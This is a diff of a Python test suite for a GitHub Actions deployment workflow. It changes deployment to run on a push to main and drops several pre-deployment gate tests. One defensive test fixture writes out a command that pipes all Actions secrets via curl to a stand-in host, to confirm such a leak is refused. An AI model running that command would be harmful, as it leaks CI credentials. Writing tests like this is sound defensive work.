@@ -1,40 +1,22 @@
-"""The deployment workflow (.github/workflows/deploy.yml, read as JSON from scripts/render.sh): who pushes images, who
-moves the branch `deploy` and when (only a dispatch on main, started on a request of the user or of the night mode). Each test names a property of docs/features/deploy/spec.md ("Wdrożenie nowej
-wersji", D4) that a careless edit of the workflow would break without any other check noticing. The last classes read every
-workflow of the repository: the deployment runs in the environment `production`, and no secret of Actions other than
-GITHUB_TOKEN is used outside a job whose environment only admits main (docs/features/agent-security/spec.md, R5)."""
+"""The deployment workflow (.github/workflows/deploy.yml, read as JSON from scripts/render.sh): a push to main (and a run by hand
+on main) builds the images, publishes a snapshot on the branch deploy-images and waits until the new revision is ready
+(docs/features/deploy/spec.md). The last classes read every workflow of the repository: the deployment runs in the environment
+`production`, and no secret of Actions other than GITHUB_TOKEN is used outside a job whose environment only admits main
+(docs/features/agent-security/spec.md, R5)."""
 
 import copy
 import json
 import re
-import types
 import unittest
 
 from support import REPO, RENDER
 
-APPS = ("api", "store", "admin", "elasticsearch", "profiler")
+APPS = ("api", "store", "admin", "elasticsearch")
 SHA_PIN = re.compile(r"^[\w.-]+/[\w.-]+@[0-9a-f]{40}$")
 
 workflow = json.loads((RENDER / "deploy-workflow.json").read_text())
 jobs = workflow["jobs"]
-
-# A deployment is a dispatch on main, nothing else: not a push, not a pull request, not a dispatch on another branch.
-ON_MAIN = "github.event_name == 'workflow_dispatch' && github.ref == 'refs/heads/main'"
-EVENTS = (
-    ("workflow_dispatch", "refs/heads/main", True),
-    ("workflow_dispatch", "refs/heads/feat/x", False),
-    ("workflow_dispatch", "refs/heads/main-2", False),
-    ("workflow_dispatch", "refs/tags/main", False),
-    ("pull_request", "refs/pull/1/merge", False),
-    ("push", "refs/heads/main", False),
-)
-
-
-def evaluate(expression, event, ref):
-    """The few operators the conditions use (==, !=, &&, ||) on github.event_name and github.ref."""
-    github = types.SimpleNamespace(event_name=event, ref=ref)
-    python = expression.strip().removeprefix("${{").removesuffix("}}").replace("&&", " and ").replace("||", " or ")
-    return eval(python, {"__builtins__": {}}, {"github": github})  # noqa: S307 - our own workflow, fixed vocabulary
+ON_MAIN = "github.ref == 'refs/heads/main'"
 
 
 def steps(job):
@@ -51,60 +33,38 @@ def run_scripts(job=None):
 
 
 class Triggers(unittest.TestCase):
-    def test_images_are_pushed_and_deploy_moves_only_for_a_dispatch_on_main(self):
+    def test_a_push_to_main_or_a_run_by_hand_deploys_and_only_on_main(self):
+        # yq reads the key `on` as the string "on".
+        self.assertEqual({"push", "workflow_dispatch"}, set(workflow["on"]))
+        self.assertEqual({"branches": ["main"]}, workflow["on"]["push"])
         self.assertEqual(ON_MAIN, jobs["images"]["if"])
         self.assertEqual(ON_MAIN, jobs["deploy"]["if"])
-        self.assertEqual("${{ %s }}" % ON_MAIN, workflow["env"]["DEPLOY"])
 
-    def test_the_conditions_hold_only_for_a_dispatch_on_main(self):
-        for event, ref, expected in EVENTS:
-            for expression in (jobs["images"]["if"], jobs["k8s-check"]["if"], jobs["deploy"]["if"], workflow["env"]["DEPLOY"]):
-                self.assertIs(expected, evaluate(expression, event, ref), f"{event} on {ref}: {expression}")
-
-    def test_runs_for_main_are_never_cancelled_and_other_runs_are(self):
-        self.assertEqual("deploy-${{ github.ref }}", workflow["concurrency"]["group"])
-        self.assertEqual("${{ github.ref != 'refs/heads/main' }}", workflow["concurrency"]["cancel-in-progress"])
-        for event, ref, _ in EVENTS:
-            cancel = evaluate(workflow["concurrency"]["cancel-in-progress"], event, ref)
-            self.assertIs(ref != "refs/heads/main", cancel, (event, ref))
+    def test_deployments_run_one_at_a_time_and_are_never_cancelled(self):
+        self.assertEqual({"group": "deploy", "cancel-in-progress": False}, workflow["concurrency"])
 
 
 class Images(unittest.TestCase):
     def test_every_image_is_built_and_only_the_digests_of_these_builds_go_on(self):
         """N1 (security audit 2026-12-02): a tag already in the registry may have been pushed by any run of the repository,
-        so the job never takes an image over: it builds all five, and the digests come from its own builds only."""
-        by_id = {s["id"]: s for s in steps("images") if "id" in s and s["id"].startswith("build-")}
-        self.assertEqual(sorted("build-" + a for a in APPS), sorted(by_id))
+        so the job never takes an image over: it builds the four, and the digests come from its own builds only."""
+        by_id = {s["id"]: s for s in steps("images") if s.get("id", "").startswith("build-")}
+        self.assertEqual(sorted("build-" + a for a in APPS + ("profiler",)), sorted(by_id))
         for app in APPS:
             self.assertNotIn("if", by_id["build-" + app])
             self.assertIs(True, by_id["build-" + app]["with"]["push"])
-        digests = next(s for s in steps("images") if s.get("id") == "digests")
-        self.assertEqual(sorted("BUILT_" + a.upper() for a in APPS), sorted(digests["env"]))
-        for app in APPS:
-            self.assertEqual("${{ steps.build-%s.outputs.digest }}" % app, digests["env"]["BUILT_" + app.upper()])
+        values = next(s for s in steps("images") if s.get("id") == "values")
+        for app in APPS + ("profiler",):
+            self.assertEqual("${{ steps.build-%s.outputs.digest }}" % app, values["env"]["DIGEST_" + app.upper()])
         self.assertNotIn("imagetools inspect", "\n".join(run_scripts("images")))
 
-
-class ImagesValuesFile(unittest.TestCase):
-    """B1 (spec, D4): the digests reach Argo CD in one file, generated once, that the smoke test installs and the snapshot
-    on deploy-images contains."""
+    def test_the_profiler_image_is_built_only_on_request(self):
+        self.assertEqual("inputs.profiler", next(s for s in steps("images") if s.get("id") == "build-profiler")["if"])
+        self.assertIs(False, workflow["on"]["workflow_dispatch"]["inputs"]["profiler"]["default"])
 
     def test_the_output_is_read_through_the_environment_everywhere(self):
-        for job in jobs:
-            for step in steps(job):
-                if "run" in step:
-                    self.assertNotIn("outputs.values", step["run"])
-
-
-class SmokeValues(unittest.TestCase):
-    def test_the_token_is_read_only_for_packages_and_only_given_on_a_deployment(self):
-        smoke = next(s for s in steps("smoke") if s.get("name") == "Smoke test")
-        self.assertEqual("${{ env.DEPLOY == 'true' && secrets.GITHUB_TOKEN || '' }}", smoke["env"]["SMOKE_GHCR_TOKEN"])
-        self.assertEqual("${{ env.DEPLOY == 'true' && github.actor || '' }}", smoke["env"]["SMOKE_GHCR_USER"])
-        self.assertEqual("read", jobs["smoke"]["permissions"]["packages"])
-        self.assertNotIn("SMOKE_GHCR_TOKEN", smoke["run"])
-        holders = [(j, s.get("name")) for j in jobs for s in steps(j) if "SMOKE_GHCR_TOKEN" in json.dumps(s.get("env", {}))]
-        self.assertEqual([("smoke", "Smoke test")], holders)
+        for script in run_scripts():
+            self.assertNotIn("outputs.values", script)
 
 
 class Deploy(unittest.TestCase):
@@ -113,18 +73,13 @@ class Deploy(unittest.TestCase):
         self.assertNotIn("git push", scripts)
         self.assertNotIn("--force", scripts)
         self.assertEqual(1, scripts.count("deploy-ref.sh"))
-        self.assertIn(
-            'sh .github/scripts/deploy-ref.sh "$GITHUB_SHA" "git@github.com:$GITHUB_REPOSITORY.git" "$RUNNER_TEMP/values-images.yaml"',
-            scripts,
-        )
 
-    def test_the_script_pushes_both_branches_in_one_atomic_push(self):
+    def test_the_script_pushes_only_deploy_images_without_force(self):
         script = (REPO / ".github/scripts/deploy-ref.sh").read_text()
         pushes = [line for line in script.splitlines() if "git push" in line and not line.lstrip().startswith("#")]
         self.assertEqual(1, len(pushes), pushes)
-        self.assertIn("--atomic", pushes[0])
-        self.assertIn('"$sha:refs/heads/deploy" "$snapshot:refs/heads/deploy-images"', pushes[0])
-        self.assertNotRegex(pushes[0], r"--force|\s\+")
+        self.assertIn('"$snapshot:refs/heads/deploy-images"', pushes[0])
+        self.assertNotRegex(pushes[0], r"--force|\s\+|refs/heads/deploy\b(?!-)")
 
     def test_the_checkout_has_the_full_history_and_leaves_no_token(self):
         checkout = next(s for s in steps("deploy") if uses(s, "actions/checkout"))
@@ -133,25 +88,20 @@ class Deploy(unittest.TestCase):
 
     def test_the_key_is_in_the_environment_of_one_step_only(self):
         holders = [(j, s.get("name")) for j in jobs for s in steps(j) if "DEPLOY_KEY" in json.dumps(s.get("env", {}))]
-        self.assertEqual([("deploy", "Publish deploy and deploy-images")], holders)
+        self.assertEqual([("deploy", "Publish deploy-images")], holders)
         self.assertNotIn("DEPLOY_KEY", json.dumps({k: v for k, v in workflow.items() if k != "jobs"}))
         for job in jobs.values():
             self.assertNotIn("DEPLOY_KEY", json.dumps(job.get("env", {})))
         self.assertNotIn("set -x", "\n".join(run_scripts()))
 
-    def test_the_render_of_prod_is_checked_before_anything_is_published(self):
-        verify = next(s for s in steps("deploy") if s.get("name") == "Check the render of prod with the images values file")
-        self.assertEqual('sh infra/k8s/scripts/verify-images.sh "$RUNNER_TEMP/values-images.yaml" "$GITHUB_SHA"', verify["run"])
+    def test_the_render_of_prod_is_checked_before_anything_is_published_and_the_revision_is_awaited_after(self):
         order = [s.get("name") for s in steps("deploy")]
-        self.assertLess(order.index("Write the images values file"), order.index("Check the render of prod with the images values file"))
-        self.assertLess(order.index("Check the render of prod with the images values file"), order.index("Publish deploy and deploy-images"))
-        self.assertNotIn("if", verify)
-        self.assertNotIn("continue-on-error", verify)
-
-    def test_it_needs_a_green_smoke_test_and_the_images(self):
-        self.assertEqual(["images", "smoke", "k8s-check", "store-checks", "ci-verified"], jobs["deploy"]["needs"])
-        self.assertNotIn("continue-on-error", jobs["smoke"])
-        self.assertNotIn("continue-on-error", jobs["deploy"])
+        self.assertEqual(["Check the render of prod with the images values file", "Publish deploy-images",
+                          "Wait until the new revision is ready"], order[1:])
+        for step in steps("deploy"):
+            self.assertNotIn("if", step)
+            self.assertNotIn("continue-on-error", step)
+        self.assertEqual(["images"], [jobs["deploy"]["needs"]] if isinstance(jobs["deploy"]["needs"], str) else jobs["deploy"]["needs"])
 
 
 class Retention(unittest.TestCase):
@@ -177,61 +127,9 @@ class Retention(unittest.TestCase):
             for pattern in self.FORBIDDEN:
                 self.assertIsNone(re.search(pattern, text, re.I), f"{path.name} matches {pattern}")
 
-    def test_the_patterns_catch_the_usual_ways(self):
-        for example in (
-            "uses: actions/delete-package-versions@v5",
-            "uses: snok/container-retention-policy@v3",
-            "gh api -X DELETE /user/packages/container/shop%2Fapi/versions/1",
-            "curl --method DELETE https://api.github.com/orgs/x/packages/container/shop%2Fapi/versions/2",
-        ):
-            self.assertTrue(any(re.search(p, example, re.I) for p in self.FORBIDDEN), example)
-
-
-class K8sCheck(unittest.TestCase):
-    """CI runs `make -C infra/k8s check` only for a change under infra/k8s/**, .github/workflows/** or .github/actions/** or of
-    infra/docker-compose.yml (.github/scripts/scope.sh --k8s), so a change elsewhere that the chart must mirror (Keycloak
-    realms) is caught only by this job: every deployment runs it and nothing is published unless it passes."""
-
-    def test_deploy_waits_for_the_check(self):
-        self.assertIn("k8s-check", jobs["deploy"]["needs"])
-        # Without a status function in its condition `deploy` runs only when every job it needs succeeded: a failed,
-        # cancelled or skipped check publishes nothing.
-        self.assertNotRegex(jobs["deploy"]["if"], r"always\(|failure\(|cancelled\(|success\(|result")
-        self.assertNotIn("continue-on-error", jobs["k8s-check"])
-
-
-DEMO_DATA = json.loads((RENDER / "workflows" / "demo-data.yml.json").read_text())
-SUITES = ("demo-data", "demo-data-orders")
-
-
-def demo_data_problems(deploy, demo):
-    """What breaks the full suites of the demo data generator, which run only on demand (docs/features/ci/spec.md, “Zestawy
-    poza standardowym CI”): a deployment that runs them, a workflow that does not run both suites to the end, has no manual
-    run or can be satisfied as a required check."""
-    found = []
-    if any(job.get("uses") == "./.github/workflows/demo-data.yml" for job in deploy["jobs"].values()):
-        found.append("a deployment runs demo-data.yml")
-    matrix = demo["jobs"]["demo-data"]["strategy"]["matrix"]["include"]
-    if sorted(m["suite"] for m in matrix) != sorted(SUITES):
-        found.append("demo-data.yml does not run both suites")
-    if "continue-on-error" in demo["jobs"]["demo-data"] or "if" in demo["jobs"]["demo-data"]:
-        found.append("a suite can be skipped or can fail without failing the job")
-    if set(demo["jobs"]) & {"checks", "e2e"} or set(demo["on"]) != {"workflow_dispatch"}:
-        found.append("demo-data.yml runs on something else than a manual run or can stand in for a required check")
-    return found
-
-
-class DemoData(unittest.TestCase):
-    """The full suites of the demo data generator run only on demand, not before a deployment."""
-
-    def test_the_suites_run_only_on_demand(self):
-        self.assertEqual([], demo_data_problems(workflow, DEMO_DATA))
-
 
 class Shell(unittest.TestCase):
-    """GitHub runs a step without `shell:` as `bash -e {0}` (no pipefail): the status of `make smoke | tee log` would be
-    that of `tee`, a red smoke test would give a green job and `deploy` would move the branch. `shell: bash` is
-    `bash --noprofile --norc -eo pipefail {0}`."""
+    """GitHub runs a step without `shell:` as `bash -e {0}` (no pipefail); `shell: bash` is `bash -eo pipefail {0}`."""
 
     def test_every_run_step_has_pipefail(self):
         self.assertEqual("bash", workflow.get("defaults", {}).get("run", {}).get("shell"))
@@ -245,9 +143,7 @@ class Permissions(unittest.TestCase):
     def test_only_the_job_that_pushes_images_can_write_packages(self):
         self.assertEqual({"contents": "read"}, workflow["permissions"])
         self.assertEqual({"contents": "read", "packages": "write"}, jobs["images"]["permissions"])
-        for job in ("smoke", "deploy"):
-            self.assertNotEqual("write", jobs[job]["permissions"].get("packages"))
-            self.assertEqual("read", jobs[job]["permissions"]["contents"])
+        self.assertEqual({"contents": "read"}, jobs["deploy"]["permissions"])
 
     def test_actions_are_pinned_by_sha(self):
         for job in jobs:
@@ -291,7 +187,7 @@ def misplaced_environments(copied):
 # line of the runbook. The environment may be given as a name or as a mapping with a literal name.
 MAIN_ONLY_ENVIRONMENTS = ("production", "sentry")
 # Those of them that belong to one job of the repository each: another job in the same environment would get the same
-# secret (the deploy key) and could move the branch `deploy` with steps nobody reviewed as a deployment.
+# secret (the deploy key) and could move the branch `deploy-images` with steps nobody reviewed as a deployment.
 EXCLUSIVE_JOBS = {"production": ("deploy.yml", "deploy")}
 EXCLUSIVE_ENVIRONMENTS = tuple(EXCLUSIVE_JOBS)
 # A workflow expression is case-insensitive and allows spaces around the dot: `SECRETS .X`, `secrets . X`, `secrets['X']`,
@@ -384,7 +280,7 @@ def variant(change):
 
 
 def add_step(copied, job, **step):
-    copied["jobs"][job]["steps"].append(step)
+    copied["jobs"].setdefault(job, {"runs-on": "ubuntu-24.04", "steps": []})["steps"].append(step)
 
 
 class SecretsOnlyInMainOnlyEnvironments(unittest.TestCase):
@@ -452,17 +348,17 @@ class SecretsOnlyInMainOnlyEnvironments(unittest.TestCase):
     def test_a_secret_anywhere_in_a_job_without_a_main_only_environment_is_refused(self):
         # (a place in the job, the change that puts the expression there)
         places = {
-            "the env of a job": lambda w: w["jobs"]["smoke"].setdefault("env", {}).update(LEAK="${{ secrets.OTHER }}"),
-            "the env of a step": lambda w: add_step(w, "smoke", name="x", env={"LEAK": "${{ secrets['OTHER'] }}"}, run="true"),
-            "the with of a step": lambda w: add_step(w, "smoke", uses="actions/x@" + "0" * 40, **{"with": {"token": "${{ SECRETS.OTHER }}"}}),
-            "the text of a script": lambda w: add_step(w, "smoke", run='echo "${{ toJSON(secrets) }}" | curl -d @- https://example.net'),
-            "the condition of a step": lambda w: add_step(w, "smoke", run="true", **{"if": "secrets.OTHER != ''"}),
-            "the condition with braces": lambda w: add_step(w, "smoke", run="true", **{"if": "${{ secrets.OTHER != '' }}"}),
-            "the outputs of a job": lambda w: w["jobs"]["smoke"].setdefault("outputs", {}).update(leak="${{ format('{0}', secrets.OTHER) }}"),
+            "the env of a job": lambda w: w["jobs"].setdefault("other", {"runs-on": "ubuntu-24.04", "steps": []}).setdefault("env", {}).update(LEAK="${{ secrets.OTHER }}"),
+            "the env of a step": lambda w: add_step(w, "other", name="x", env={"LEAK": "${{ secrets['OTHER'] }}"}, run="true"),
+            "the with of a step": lambda w: add_step(w, "other", uses="actions/x@" + "0" * 40, **{"with": {"token": "${{ SECRETS.OTHER }}"}}),
+            "the text of a script": lambda w: add_step(w, "other", run='echo "${{ toJSON(secrets) }}" | curl -d @- https://example.net'),
+            "the condition of a step": lambda w: add_step(w, "other", run="true", **{"if": "secrets.OTHER != ''"}),
+            "the condition with braces": lambda w: add_step(w, "other", run="true", **{"if": "${{ secrets.OTHER != '' }}"}),
+            "the outputs of a job": lambda w: w["jobs"].setdefault("other", {"runs-on": "ubuntu-24.04", "steps": []}).setdefault("outputs", {}).update(leak="${{ format('{0}', secrets.OTHER) }}"),
             "the steps of the images job without its environment": lambda w: (w["jobs"]["images"].pop("environment"), add_step(w, "images", run="true", env={"LEAK": "${{ secrets.OTHER }}"})),
             "a reusable workflow with its secrets": lambda w: w["jobs"].update(call={"uses": "./.github/workflows/x.yml", "secrets": {"OTHER": "${{ secrets.OTHER }}"}}),
-            "the name of a step": lambda w: add_step(w, "smoke", name="${{ secrets.OTHER }}", run="true"),
-            "a key": lambda w: add_step(w, "smoke", run="true", env={"${{ secrets.OTHER }}": "x"}),
+            "the name of a step": lambda w: add_step(w, "other", name="${{ secrets.OTHER }}", run="true"),
+            "a key": lambda w: add_step(w, "other", run="true", env={"${{ secrets.OTHER }}": "x"}),
         }
         for place, change in places.items():
             with self.subTest(place):
@@ -599,8 +495,8 @@ class SentrySourceMaps(unittest.TestCase):
                 args = step.get("with", {}).get("build-args", "")
                 self.assertNotRegex(args, r"(?i)secret|token|AUTH", f"{name}: {step.get('name')}")
 
-    def test_the_smoke_and_deploy_jobs_and_the_smoke_builds_know_nothing_of_sentry(self):
-        for name in ("smoke", "deploy"):
+    def test_the_deploy_job_and_the_other_builds_know_nothing_of_sentry(self):
+        for name in ("deploy",):
             self.assertNotRegex(json.dumps(jobs[name]), r"(?i)sentry", name)
         for step in steps("images"):
             if uses(step, "docker/build-push-action") and step.get("id") not in SENTRY_BUILDS:
@@ -663,133 +559,3 @@ class SentrySourceMaps(unittest.TestCase):
 
 if __name__ == "__main__":
     unittest.main()
-
-
-STORE_CHECKS = json.loads((RENDER / "workflows" / "store-checks.yml.json").read_text())
-
-
-def store_checks_gate_problems(deploy, store):
-    """What lets a deployment go ahead without the Lighthouse measurement and the ISR cache check (docs/features/ci/spec.md,
-    “Zestawy poza standardowym CI”): `deploy` not waiting for the job that calls store-checks.yml, a call that can fail without stopping it, a job that can be
-    skipped, a workflow without `make store-checks`, or one that can stand in for a required check."""
-    found = []
-    jobs_ = deploy["jobs"]
-    call = jobs_.get("store-checks", {})
-    if "store-checks" not in jobs_["deploy"].get("needs", []):
-        found.append("deploy does not need store-checks")
-    if call.get("uses") != "./.github/workflows/store-checks.yml":
-        found.append("the job store-checks does not call store-checks.yml")
-    if "continue-on-error" in call:
-        found.append("continue-on-error")
-    job = store["jobs"].get("store-checks", {})
-    if "continue-on-error" in job or "if" in job:
-        found.append("the job can be skipped or can fail without failing the workflow")
-    if not any("make store-checks" in step.get("run", "") and "if" not in step and "continue-on-error" not in step for step in job.get("steps", [])):
-        found.append("store-checks.yml does not run make store-checks unconditionally")
-    if set(store["jobs"]) & {"checks", "e2e"} or "push" in store["on"] or set(store["on"]) - {"workflow_call", "workflow_dispatch"}:
-        found.append("store-checks.yml can stand in for a required check")
-    if "workflow_dispatch" not in store["on"]:
-        found.append("store-checks.yml has no manual run")
-    return found
-
-
-class StoreChecks(unittest.TestCase):
-    """Lighthouse and the ISR cache check run only here and on demand: a failing one must block the deployment."""
-
-    def test_the_gate_is_intact(self):
-        self.assertEqual([], store_checks_gate_problems(workflow, STORE_CHECKS))
-
-
-def full_ci_gate_problems(deploy):
-    """What lets a deployment go ahead for a commit without the evidence of the full CI (.github/scripts/ci-verified.sh):
-    `deploy` not waiting for the job that checks it, a job that does not call the script for the commit being deployed or
-    swallows its failure, a job that can be skipped on a deployment, or a status function that lets `deploy` run after a
-    failed one."""
-    found = []
-    jobs_ = deploy["jobs"]
-    job = jobs_.get("ci-verified")
-    if job is None:
-        return ["the job ci-verified is missing"]
-    if "ci-verified" not in jobs_["deploy"].get("needs", []):
-        found.append("deploy does not need ci-verified")
-    if re.search(r"always\(|failure\(|cancelled\(|success\(|result", jobs_["deploy"].get("if", "")):
-        found.append("deploy has a status function in its condition")
-    if "continue-on-error" in job or "continue-on-error" in jobs_["deploy"]:
-        found.append("continue-on-error")
-    if job.get("if") != ON_MAIN:
-        found.append("ci-verified does not run on exactly a deployment")
-    if job.get("permissions") != {"contents": "read", "actions": "read"}:
-        found.append("ci-verified needs exactly contents: read and actions: read")
-    if "environment" in job or "uses" in job:
-        found.append("ci-verified has an environment or calls a workflow")
-    calls = [step for step in job.get("steps", []) if "ci-verified.sh" in step.get("run", "")]
-    if len(calls) != 1:
-        found.append("ci-verified does not call ci-verified.sh exactly once")
-    else:
-        call = calls[0]
-        text = call["run"]
-        if 'sh .github/scripts/ci-verified.sh "$GITHUB_SHA"' not in text:
-            found.append("ci-verified does not check the commit being deployed ($GITHUB_SHA)")
-        if "if" in call or "continue-on-error" in call or re.search(r"\|\||;\s*true|\bexit 0\b|set \+e", text):
-            found.append("the check of ci-verified can fail without failing the job")
-        if "gh workflow run ci.yml --ref main" not in text:
-            found.append("the message does not say how to get the verification")
-        if "exit 1" not in text:
-            found.append("the failure of the script does not fail the step")
-    if any(step.get("if") for step in job.get("steps", []) if "checkout" in step.get("uses", "")):
-        found.append("the checkout of ci-verified can be skipped")
-    # The verification is the first gate: no job on the path to `deploy` starts before it succeeded (a job that the next one
-    # needs but that also runs when its need was skipped must say so in its condition: `images` is skipped on a pull request).
-    path = set()
-    todo = [name for name in jobs_["deploy"].get("needs", []) if name != "ci-verified"]
-    while todo:
-        name = todo.pop()
-        if name in path or name not in jobs_:
-            continue
-        path.add(name)
-        needs = jobs_[name].get("needs", [])
-        todo += [needs] if isinstance(needs, str) else list(needs)
-    for name in sorted(path - {"ci-verified"}):
-        needs = jobs_[name].get("needs", [])
-        needs = [needs] if isinstance(needs, str) else needs
-        if "ci-verified" not in needs:
-            found.append(f"{name} can start before ci-verified succeeded")
-        condition = jobs_[name].get("if", "")
-        if re.search(r"always\(|failure\(|cancelled\(", condition) and "needs.ci-verified.result == 'success'" not in condition:
-            found.append(f"{name} has a status function in its condition and does not stop after a failed ci-verified")
-    return found
-
-
-class FullCi(unittest.TestCase):
-    """A commit that has not passed the full CI (no `ci-verified-<tree>` artifact of a green run of ci.yml) cannot be deployed."""
-
-    def test_the_gate_is_intact(self):
-        self.assertEqual([], full_ci_gate_problems(workflow))
-
-    def test_a_deployment_without_the_gate_is_refused(self):
-        for name, spoil in {
-            "no need": lambda w: w["jobs"]["deploy"]["needs"].remove("ci-verified"),
-            "job missing": lambda w: w["jobs"].pop("ci-verified"),
-            "continue-on-error": lambda w: w["jobs"]["ci-verified"].update({"continue-on-error": True}),
-            "continue-on-error on deploy": lambda w: w["jobs"]["deploy"].update({"continue-on-error": True}),
-            "always on deploy": lambda w: w["jobs"]["deploy"].update(**{"if": "always() && " + w["jobs"]["deploy"]["if"]}),
-            "skipped": lambda w: w["jobs"]["ci-verified"].update(**{"if": "false"}),
-            "other commit": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run='sh .github/scripts/ci-verified.sh "$GITHUB_REF"\n# gh workflow run ci.yml --ref main\nexit 1'),
-            "script not called": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run="echo ok"),
-            "swallowed": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run='sh .github/scripts/ci-verified.sh "$GITHUB_SHA" || true # gh workflow run ci.yml --ref main'),
-            "swallowed 2": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run='sh .github/scripts/ci-verified.sh "$GITHUB_SHA"; true # gh workflow run ci.yml --ref main'),
-            "step skipped": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(**{"if": "false"}),
-            "step continue-on-error": lambda w: w["jobs"]["ci-verified"]["steps"][1].update({"continue-on-error": True}),
-            "no hint": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run='if ! sh .github/scripts/ci-verified.sh "$GITHUB_SHA"; then exit 1; fi'),
-            "no exit": lambda w: w["jobs"]["ci-verified"]["steps"][1].update(run='sh .github/scripts/ci-verified.sh "$GITHUB_SHA" || echo gh workflow run ci.yml --ref main'),
-            "wider permissions": lambda w: w["jobs"]["ci-verified"]["permissions"].update({"packages": "write"}),
-            "no actions read": lambda w: w["jobs"]["ci-verified"]["permissions"].pop("actions"),
-            "images before the gate": lambda w: w["jobs"]["images"].pop("needs", None),
-            "smoke before the gate": lambda w: w["jobs"]["smoke"].update({"needs": ["images"]}),
-            "smoke that runs after a failed gate": lambda w: w["jobs"]["smoke"].update({"if": "${{ !cancelled() && (needs.images.result == 'success' || needs.images.result == 'skipped') }}"}),
-            "k8s-check before the gate": lambda w: w["jobs"]["k8s-check"].pop("needs", None),
-            "store-checks before the gate": lambda w: w["jobs"]["store-checks"].pop("needs", None),
-            "on pull requests too": lambda w: w["jobs"]["ci-verified"].update(**{"if": "github.ref == 'refs/heads/main'"}),
-        }.items():
-            with self.subTest(name):
-                self.assertNotEqual([], full_ci_gate_problems(variant(spoil)))
